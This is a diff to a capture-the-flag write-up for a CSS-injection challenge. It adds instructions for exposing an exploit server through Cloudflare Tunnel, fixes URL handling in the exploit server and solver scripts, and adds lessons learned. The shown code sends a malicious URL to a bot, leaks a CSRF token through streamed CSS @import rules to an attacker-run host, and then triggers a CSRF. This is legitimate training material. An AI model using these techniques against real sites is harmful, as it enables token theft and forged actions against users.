@@ -273,15 +273,31 @@ The exploit consists of two coordinated scripts:
 
 ### Running the Exploit
 
-1. In the first terminal, start the CSS streaming exploit server:
+When running against a remote challenge (e.g. HackingHub or a cloud lab), the exploit server must be accessible to the remote bot over the internet. 
+
+> **Important Note on HTTP Tunnels:** Many free tunneling services (such as free ngrok or Pinggy) serve an HTML anti-phishing warning screen ("Caution: Make sure you trust this website before entering..."). When Chromium encounters an HTML response inside a CSS `@import url(...)`, the CSS parser discards the response as a syntax error. To avoid this, use **Cloudflare Tunnel (`cloudflared`)**, which provides transparent HTTPS tunneling with zero interstitial warning screens.
+
+#### 1. Start the Cloudflare Tunnel
 ```bash
-node solution/exploit.js
+cloudflared tunnel --url http://localhost:5001
+# Note the generated URL, e.g. https://<tunnel>.trycloudflare.com
 ```
 
-2. In a second terminal, execute the automated solver:
+#### 2. Start the Exploit Server
 ```bash
-python3 solution/solve.py
+cd solution
+EXPLOIT_HOST="https://<tunnel>.trycloudflare.com" node exploit.js
 ```
+
+#### 3. Run the Automated Solver
+```bash
+cd solution
+APP_URL="https://<challenge-id>.ctfhub.io/" \
+EXPLOIT_CONTAINER_URL="https://<tunnel>.trycloudflare.com" \
+python3 solve.py
+```
+
+*(For local testing with Docker, you can simply run `node solution/exploit.js` and `python3 solution/solve.py` with the default settings).*
 
 ### Exploit Server (`solution/exploit.js`)
 
@@ -290,7 +306,7 @@ const http = require('http');
 const url = require('url');
 const port = 5001;
 
-const HOSTNAME = process.env.EXPLOIT_HOST || 'http://host.docker.internal:5001';
+const HOSTNAME = (process.env.EXPLOIT_HOST || 'http://host.docker.internal:5001').replace(/\/+$/, '');
 const DEBUG = false;
 
 var prefix = "", postfix = "";
@@ -393,9 +409,9 @@ import os
 import time
 import requests
 
-APP_URL = os.getenv('APP_URL', 'http://localhost:8000/')
-EXPLOIT_HOST_URL = os.getenv('EXPLOIT_HOST_URL', 'http://127.0.0.1:5001/')
-EXPLOIT_CONTAINER_URL = os.getenv('EXPLOIT_CONTAINER_URL', 'http://host.docker.internal:5001/')
+APP_URL = os.getenv('APP_URL', 'http://localhost:8000/').rstrip('/') + '/'
+EXPLOIT_HOST_URL = os.getenv('EXPLOIT_HOST_URL', 'http://127.0.0.1:5001/').rstrip('/') + '/'
+EXPLOIT_CONTAINER_URL = os.getenv('EXPLOIT_CONTAINER_URL', 'http://host.docker.internal:5001/').rstrip('/') + '/'
 
 session = requests.Session()
 
@@ -431,8 +447,12 @@ print("[+] Submitting malicious URL to bot:", malicious_url)
 
 payload = {'url': malicious_url, "csrf_token": csrf_token}
 try:
-    response = session.post(APP_URL + 'report', data=payload, timeout=20)
+    response = session.post(APP_URL + 'report/', data=payload, timeout=20)
     print("[+] Bot report response status:", response.status_code)
+    if "Bot successfully visited" in response.text:
+        print("[+] Bot triggered successfully!")
+    elif "alert alert-danger" in response.text or "error" in response.text:
+        print("[!] Warning from server:", [line.strip() for line in response.text.splitlines() if "alert" in line])
 except requests.exceptions.Timeout:
     print("[+] Request timed out waiting for bot, checking leaked token...")
 
@@ -474,8 +494,10 @@ print("[+] Created report URL:", report_url)
 
 # 7. Ask bot to visit the report URL (triggers the CSRF)
 payload = {'url': report_url, "csrf_token": csrf_token}
-res_bot = session.post(APP_URL + 'report', data=payload, timeout=20)
+res_bot = session.post(APP_URL + 'report/', data=payload, timeout=20)
 print("[+] Bot visited report status:", res_bot.status_code)
+if "Bot successfully visited" in res_bot.text:
+    print("[+] Bot visited CSRF report successfully!")
 
 # 8. Check for flag
 dashboard_html = session.get(APP_URL).text
@@ -515,3 +537,5 @@ print("="*50)
 * **Recursive CSS `@import` defeats session rotation and tight timeouts:** Standard single-character CSS exfiltration fails when tokens are long or bot lifespans are short. Streaming bi-directional `@import` rules allows full token recovery within a single browser navigation.
 * **Cascading specificity matters in dynamic CSS injection:** When streaming stylesheets dynamically into Chromium, selector specificity must increase monotonically on every iteration to override earlier rules.
 * **`connect-src 'none'` does not block HTML form submissions:** While modern CSP policies prevent `fetch()` and `XMLHttpRequest`, top-level browser form navigations remain a viable CSRF vector when HTML forms can be rendered.
+* **HTTP tunnels with interstitial pages break CSS injection:** Many free tunneling tools (such as free ngrok and Pinggy) intercept browser visits with an anti-phishing HTML warning screen. Because browser CSS engines expect pure CSS from `@import`, receiving HTML causes Chromium to drop the stylesheet silently. Using Cloudflare Tunnel (`cloudflared`) or a public server ensures transparent delivery.
+* **Reverse proxy trailing slash redirection trap:** When deploying behind an SSL-terminating proxy, accessing endpoints without trailing slashes (e.g. `/report` instead of `/report/`) can trigger a 308 redirect that downgrades the scheme from `https` to `http` or drops the POST payload. Specifying the canonical endpoint avoids payload loss.
